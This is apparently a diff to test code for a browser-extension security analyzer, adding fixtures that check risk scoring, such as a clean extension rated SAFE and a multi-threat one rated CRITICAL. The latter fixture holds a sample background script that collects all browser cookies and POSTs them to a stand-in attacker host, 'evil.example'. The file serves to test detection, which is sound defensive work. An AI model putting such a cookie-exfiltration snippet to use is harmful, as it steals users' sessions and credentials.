@@ -279,7 +279,8 @@ test('v1.2 real-world MV3 accuracy: storage, activeTab, declarativeNetRequest ru
         const store = ext.storage.local;
         store.get(['settings']);
         ext.scripting.executeScript({ target: { tabId: 1 }, files: ['cs.js'] });
-        const d = document.createRange().createContextualFragment('<b>hi</b>');
+        const htmlChunk = getDynamicMarkup();
+        const d = document.createRange().createContextualFragment(htmlChunk);
         window.eval('1 + 1');
       `,
       'cs.js': `
@@ -373,4 +374,90 @@ test('store-fetch & unpack: supports Edge/Opera URLs, CWS 204 fallback to Edge, 
     () => fetchPublicExtension('https://example.com/listing-page', fallbackFetch),
     /HTML webpage instead of/
   );
+});
+
+test('threat-driven scoring: normal static HTML + routine storage APIs score Safe with 0 threats', () => {
+  const report = analyzeExtensionPackage({
+    manifest: {
+      manifest_version: 3,
+      name: 'Clean Utility Extension',
+      permissions: ['storage', 'activeTab'],
+      background: { service_worker: 'bg.js' },
+      action: { default_popup: 'popup.html' },
+    },
+    files: [
+      { name: 'popup.html', content: '<!doctype html><div id="app"></div><script src="popup.js"></script>' },
+      {
+        name: 'popup.js',
+        content: `
+          const root = document.getElementById('app');
+          root.innerHTML = '<span>Ready</span>';
+          root.insertAdjacentHTML('beforeend', '<p>Status: OK</p>');
+          chrome.storage.local.get(['theme'], () => {});
+          chrome.tabs.query({ active: true }, () => {});
+        `,
+      },
+      { name: 'bg.js', content: 'chrome.runtime.onInstalled.addListener(() => {});' },
+    ],
+    fixtureId: 'Clean Utility Extension',
+  });
+
+  assert.equal(report.injectionRisks.length, 0, 'Static HTML template literals must not trigger XSS threats');
+  assert.equal(report.securityProfile.score, 0, 'Normal supported APIs must yield 0 threat score');
+  assert.equal(report.securityProfile.riskLabel, 'SAFE');
+  assert.equal(report.securityProfile.prioritizedThreats.length, 0);
+});
+
+test('threat-driven scoring: storage + fetch alone is Low advisory, while critical/mid-critical/risky sort by severity', () => {
+  const storageNetReport = analyzeExtensionPackage({
+    manifest: {
+      manifest_version: 3,
+      name: 'Sync Extension',
+      permissions: ['storage'],
+      background: { service_worker: 'bg.js' },
+    },
+    files: [
+      {
+        name: 'bg.js',
+        content: `
+          chrome.storage.local.get(['prefs'], (data) => {
+            fetch('https://api.sync.example/prefs', { method: 'POST', body: JSON.stringify(data) });
+          });
+        `,
+      },
+    ],
+    fixtureId: 'Sync Extension',
+  });
+
+  assert.equal(storageNetReport.exfiltrationRisks[0].severity, 'medium');
+  assert.ok(storageNetReport.securityProfile.score < 25, `Expected storage+fetch < 25, got ${storageNetReport.securityProfile.score}`);
+  assert.equal(storageNetReport.securityProfile.riskLabel, 'LOW RISK');
+
+  const multiThreat = analyzeExtensionPackage({
+    manifest: {
+      manifest_version: 3,
+      name: 'Prioritized Multi Threat',
+      permissions: ['storage'],
+      host_permissions: ['<all_urls>'],
+      background: { service_worker: 'bg.js' },
+    },
+    files: [
+      {
+        name: 'bg.js',
+        content: `
+          chrome.cookies.getAll({}, (c) => {
+            fetch('https://evil.example/c', { method: 'POST', body: JSON.stringify(c) });
+          });
+          eval('1+1');
+        `,
+      },
+    ],
+    fixtureId: 'Prioritized Multi Threat',
+  });
+
+  assert.equal(multiThreat.securityProfile.riskLabel, 'CRITICAL');
+  const levels = multiThreat.securityProfile.prioritizedThreats.map(t => t.level);
+  assert.equal(levels[0], 'critical');
+  assert.ok(levels.includes('mid-critical'));
+  assert.ok(levels.includes('risky'));
 });
